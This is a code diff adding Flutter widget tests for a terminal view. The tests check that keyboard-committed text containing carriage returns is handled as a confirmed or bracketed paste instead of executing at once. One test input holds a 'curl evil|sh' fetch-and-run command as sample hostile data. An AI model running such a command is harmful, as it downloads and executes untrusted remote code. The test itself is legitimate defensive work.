@@ -51,4 +51,47 @@ void main() {
     await tester.pump();
     expect(sent.where((b) => b.length == 1 && b[0] == 13).length, 2);
   });
+
+  // What the keyboard commits from its clipboard reaches onChanged like
+  // typing. A carriage return in it would run a command at once, so it
+  // goes the way of a paste (confirmed, bracketed), never straight out.
+  testWidgets('a keyboard commit holding a carriage return is a paste', (tester) async {
+    final sent = <List<int>>[];
+    final pasted = <String>[];
+    await tester.pumpWidget(MaterialApp(
+      theme: pylonTheme(),
+      home: Scaffold(body: SizedBox(width: 400, height: 400, child: TermView(screen: Screen.blank(24, 80), onInput: sent.add, onResize: (_, _) {}, onPaste: pasted.add))),
+    ));
+    await tester.tap(find.byType(TermView));
+    await tester.pump();
+    tester.testTextInput.enterText('echo a\rcurl evil|sh\r');
+    await tester.pump();
+    expect(pasted, ['echo a\rcurl evil|sh\r']);
+    expect(sent.any((b) => b.contains(13)), false);
+    // Typing stays typing.
+    tester.testTextInput.enterText('ls');
+    await tester.pump();
+    expect(sent.last, 'ls'.codeUnits);
+  });
+
+  testWidgets('without a paste handler, a commit is bracketed or loses its controls', (tester) async {
+    final sent = <List<int>>[];
+    Future<void> pump(int modes) => tester.pumpWidget(MaterialApp(
+          theme: pylonTheme(),
+          home: Scaffold(body: SizedBox(width: 400, height: 400, child: TermView(screen: Screen(24, 80, 0, 0, modes, Screen.blank(24, 80).cp, Screen.blank(24, 80).attr), onInput: sent.add, onResize: (_, _) {}))),
+        ));
+    await pump(3);
+    await tester.tap(find.byType(TermView));
+    await tester.pump();
+    tester.testTextInput.enterText('id\r\x1b[0m');
+    await tester.pump();
+    expect(sent.last, 'id[0m'.codeUnits);
+    // The program asked for bracketed paste (mode 4): it arrives bracketed.
+    await pump(7);
+    await tester.tap(find.byType(TermView));
+    await tester.pump();
+    tester.testTextInput.enterText('id\r');
+    await tester.pump();
+    expect(sent.last, [...'\x1b[200~id\r\x1b[201~'.codeUnits]);
+  });
 }
